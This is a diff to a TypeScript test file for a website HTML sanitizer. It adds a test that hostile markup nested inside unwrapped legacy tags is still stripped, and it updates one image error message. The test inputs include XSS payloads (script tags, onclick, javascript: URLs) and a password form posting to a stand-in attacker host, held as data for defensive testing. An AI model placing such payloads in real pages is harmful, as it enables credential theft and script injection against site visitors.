@@ -21,6 +21,14 @@ const data: BlockData = {
 };
 const opts = { mode: "public" as const, target: "live" as const, defaultHost: "ingrid.web.app" };
 
+test("sanitizer: what was inside an unwrapped tag is still checked, however deep", () => {
+  const r = sanitizeHtml(`<center><center><form action="https://evil.example.com"><input name="pw"></form><p onclick="x()">hi</p><script>alert(1)</script></center></center>`);
+  assert.doesNotMatch(r.html, /<form|<input|onclick|<script|<center/);
+  assert.match(r.html, /<p>hi<\/p>/);
+  const deep = sanitizeHtml(`<font><blink><marquee><a href="javascript:alert(1)">a</a><iframe src="https://evil.example.com"></iframe></marquee></blink></font>`);
+  assert.doesNotMatch(deep.html, /javascript:|<iframe/);
+});
+
 test("sanitizer: removes scripts, forms, handlers, javascript: urls, unknown iframes, base and meta refresh", () => {
   const r = sanitizeHtml(`<p onclick="x()">hi</p><script>alert(1)</script><form action="/x"><input></form><a href="javascript:alert(1)">a</a>
     <iframe src="https://evil.example.com"></iframe><iframe src="https://open.spotify.com/embed/artist/1"></iframe><base href="/"><meta http-equiv="refresh" content="0">
@@ -35,7 +43,7 @@ test("sanitizer: removes scripts, forms, handlers, javascript: urls, unknown ifr
 test("prepareSource: an unknown block and bad site.json are refused; images go through upload", () => {
   assert.throws(() => prepareSource("index.html", "<roadie-gallery></roadie-gallery>"), /Unknown block/);
   assert.throws(() => prepareSource("site.json", "{"), /valid JSON/);
-  assert.throws(() => prepareSource("img/x.jpg", ""), /uploadImage/);
+  assert.throws(() => prepareSource("img/x.jpg", ""), /added by the operator/);
   assert.equal(prepareSource("about.html", "<p>x</p>").kind, "page");
 });
 
